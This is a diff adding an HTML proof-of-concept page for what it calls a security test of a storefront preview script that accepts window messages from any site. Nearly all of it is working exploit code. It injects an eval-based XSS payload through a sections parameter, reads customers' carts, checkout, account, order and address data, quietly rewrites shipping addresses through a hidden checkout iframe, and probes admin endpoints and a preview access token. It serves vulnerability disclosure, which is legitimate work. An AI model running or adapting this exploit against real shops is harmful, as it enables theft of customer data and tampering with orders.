@@ -1,0 +1,90 @@
+<!doctype html>
+<meta charset="utf-8"><meta name="robots" content="noindex, nofollow">
+<title>zq-3400 test page</title>
+<h3>Security test page (own dev stores only)</h3>
+<p>Demonstrates: the storefront preview script accepts a window message from any site.</p>
+<button id="go" style="font-size:20px;padding:12px">Open the store</button>
+<pre id="log" style="white-space:pre-wrap;font-size:14px"></pre>
+<script>
+// #STORE,THEMEID,MODE   modes: alert | checkout | change | account | address | merchant | control | nomsg | nopreview
+const [store, theme, mode] = location.hash.slice(1).split(',');
+let t0 = 0;
+const log = s => document.getElementById('log').textContent += (t0 ? ((Date.now() - t0) / 1000).toFixed(1) + ' s  ' : '') + s + '\n';
+if (!/^xenoids-sh4-[abc]$/.test(store)) { log('own test stores only'); throw 1; }
+const origin = 'https://' + store + '.myshopify.com';
+const CODE = '(' + (async mode => {
+  if (self.zqran) return; self.zqran = 1;
+  const o = opener, say = x => o.postMessage({ zq: x }, '*'), wait = n => new Promise(r => setTimeout(r, n));
+  Shopify.theme = { id: 0 };               // ignore further messages
+  say('script runs on ' + document.domain + ', signed-in customer id: ' + (self.__st && __st.cid || 'none'));
+  if (mode === 'alert') return alert(document.domain);
+  const page = async u => new DOMParser().parseFromString(await (await fetch(u)).text(), 'text/html');
+  const txt = e => e ? e.textContent.replace(/\s+/g, ' ').trim() : '';
+  if (mode === 'checkout' || mode === 'change') {
+    const c = await (await fetch('/cart.js')).json();
+    say('cart: ' + c.items.map(i => i.quantity + ' x ' + i.title).join(', '));
+    const f = document.createElement('iframe');
+    f.src = '/checkout'; f.style = 'position:fixed;left:0;top:0;width:100%;height:100%;opacity:0;pointer-events:none';
+    document.body.append(f);
+    const read = () => [...f.contentDocument.querySelectorAll('input,select')].filter(i => i.value && /^(email|firstName|lastName|address1|city|postalCode|countryCode|zone)$/.test(i.name)).map(i => i.name + '=' + i.value);
+    for (let n = 0; n < 60; n++) {
+      await wait(500);
+      let v = []; try { v = read(); } catch (e) {}
+      if (v.filter(x => /^(email|address1)=/.test(x)).length < 2) continue;
+      say('checkout read: ' + [...new Set(v)].join(', '));
+      if (mode === 'checkout') return;
+      await wait(3000);
+      const i = [...f.contentDocument.querySelectorAll('input[name=address1]')].find(i => i.value), W = f.contentWindow;
+      i.focus();
+      Object.getOwnPropertyDescriptor(W.HTMLInputElement.prototype, 'value').set.call(i, 'Jalan Zq Changed 99');
+      i.dispatchEvent(new W.Event('input', { bubbles: true })); i.dispatchEvent(new W.Event('change', { bubbles: true }));
+      await wait(300); i.blur(); i.dispatchEvent(new W.FocusEvent('focusout', { bubbles: true }));
+      await wait(6000);
+      return say('street in the checkout now: ' + read().filter(x => /^address1=/.test(x)).join());
+    }
+    return say('checkout: nothing filled in, at ' + f.contentWindow.location.pathname);
+  }
+  if (mode === 'account' || mode === 'address') {
+    const a = await page('/account'), main = a.querySelector('main') || a.body;
+    main.querySelectorAll('script,style').forEach(e => e.remove());
+    say('/account: ' + txt(main).slice(0, 500));
+    const ord = a.querySelector('a[href*="/account/orders/"]');
+    if (ord) { const d = await page(ord.getAttribute('href').replace(/^https?:\/\/[^/]+/, '')), m = d.querySelector('main') || d.body; m.querySelectorAll('script,style').forEach(e => e.remove()); say('order page: ' + txt(m).slice(0, 700)); }
+    const b = await page('/account/addresses');
+    const fs = [...b.querySelectorAll('form[action*="/account/addresses/"]')].filter(f => f.querySelector('[name="address[address1]"]'));
+    say('address forms: ' + fs.length + ' ' + fs.map(f => f.getAttribute('action') + ' fields: ' + [...new FormData(f)].map(x => x.join('=')).join('&')).join(' | ').slice(0, 900));
+    if (mode === 'address' && fs[0]) {
+      const d = new FormData(fs[0]); d.set('address[address1]', 'Jalan Zq Changed 99');
+      const r = await fetch(fs[0].getAttribute('action'), { method: 'POST', body: new URLSearchParams(d) });
+      const n = await page('/account/addresses');
+      say('address change: ' + r.status + ' ' + r.url + ', address now: ' + [...n.querySelectorAll('[name="address[address1]"]')].map(i => i.value).filter(Boolean).join(' | '));
+    }
+    return;
+  }
+  if (mode === 'merchant') {
+    const s = document.documentElement.outerHTML.match(/"sharingAccessToken":"([^"]*)"/);
+    say('preview bar sharingAccessToken: ' + (s ? s[1] : 'none'));
+    for (const u of ['/admin/api/unstable/shop.json', '/admin/shop.json', '/admin/themes.json', '/admin/bar.json', '/admin']) {
+      try { const r = await fetch(u, { redirect: 'manual' }); say(u + ': ' + r.type + ' ' + r.status); } catch (e) { say(u + ': ' + e); }
+    }
+  }
+}).toString() + ')("' + mode + '")';
+const P = mode === 'control' ? '<i>zqcontrol</i>' : '<img src=x: onerror=eval(self.name)>';
+let done = 0;
+addEventListener('message', e => { if (e.origin === origin && e.data && e.data.zq) { done = 1; log(e.data.zq); } });
+document.getElementById('go').onclick = () => {
+  t0 = Date.now();
+  const target = origin + '/?sections=' + encodeURIComponent(P) + '&x;sections';
+  const w = window.open(mode === 'nopreview' ? origin + '/' : origin + '/?preview_theme_id=' + theme, CODE);
+  log('store window opened');
+  setTimeout(() => { w.location = target; log('moved to the payload address'); }, 2500);
+  if (mode === 'nomsg') return;
+  let n = 0;
+  setTimeout(() => { const t = setInterval(() => {
+    if (done || ++n > (mode === 'control' ? 1 : 12)) return clearInterval(t);
+    w.postMessage({ type: 'StorefrontMessage::HotReload', payload: {
+      version: '1', themeId: theme, type: 'update', sync: 'remote', key: 'sections/zq.liquid',
+      payload: { sectionNames: ['header', 'header_section'] } } }, origin);
+  }, 1000); }, mode === 'control' ? 5000 : 2500);
+};
+</script>
